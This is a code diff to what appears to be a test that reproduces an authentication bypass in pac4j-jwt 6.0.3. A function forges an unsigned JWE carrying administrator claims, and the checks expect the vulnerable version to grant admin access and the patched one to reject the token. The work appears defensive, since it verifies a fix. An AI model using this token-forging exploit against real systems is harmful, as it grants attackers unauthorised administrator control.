@@ -68,18 +68,11 @@ def forge_admin_token():
         "exp": int((now + timedelta(hours=1)).timestamp()),
     }
 
-    # Match the public PoC's exact token shape: an unsigned compact PlainJWT
-    # (alg=none, empty signature) becomes the claims string of the outer JWE.
-    def b64url(value):
-        if isinstance(value, str):
-            value = value.encode()
-        return base64.urlsafe_b64encode(value).rstrip(b"=").decode("ascii")
-
-    inner = ".".join((
-        b64url(json.dumps({"alg": "none"})),
-        b64url(json.dumps(claims)),
-        "",
-    ))
+    # pac4j 6.0.3's vulnerable path calls toSignedJWT() on the decrypted
+    # payload, then creates a profile from the outer EncryptedJWT if that
+    # conversion returns null. The accepted payload must therefore remain a
+    # JSON Claims Set; a compact nested PlainJWT is rejected because
+    # EncryptedJWT.getJWTClaimsSet() requires a JSON object.
     encrypted = jwt.JWT(
         header={
             "alg": "RSA-OAEP-256",
@@ -87,7 +80,7 @@ def forge_admin_token():
             "cty": "JWT",
             "kid": "enc-key-1",
         },
-        claims=inner,
+        claims=json.dumps(claims),
     )
     encrypted.make_encrypted_token(public_key)
     return encrypted.serialize()
@@ -173,19 +166,19 @@ def check_forged_token():
     response = request("GET", "/api/settings", forged)
     if EXPECT_VULNERABLE and response.status_code != 200:
         print(
-            "DEBUG: forged JWE returned HTTP "
+            "DEBUG: unsigned JSON-claims JWE returned HTTP "
             + str(response.status_code)
             + ": "
             + response.text[:1000],
             file=sys.stderr,
         )
     if not EXPECT_VULNERABLE:
-        require(response.status_code == 401, "patched pac4j-jwt rejected the same PlainJWT-in-JWE")
+        require(response.status_code == 401, "patched pac4j-jwt rejected the same unsigned JSON-claims JWE")
         return
 
     require(
         response.status_code == 200,
-        "genuine pac4j-jwt accepted the PlainJWT-in-JWE and granted administrator access"
+        "genuine pac4j-jwt accepted the unsigned JSON-claims JWE and granted administrator access"
     )
     settings = response.json()
     require(
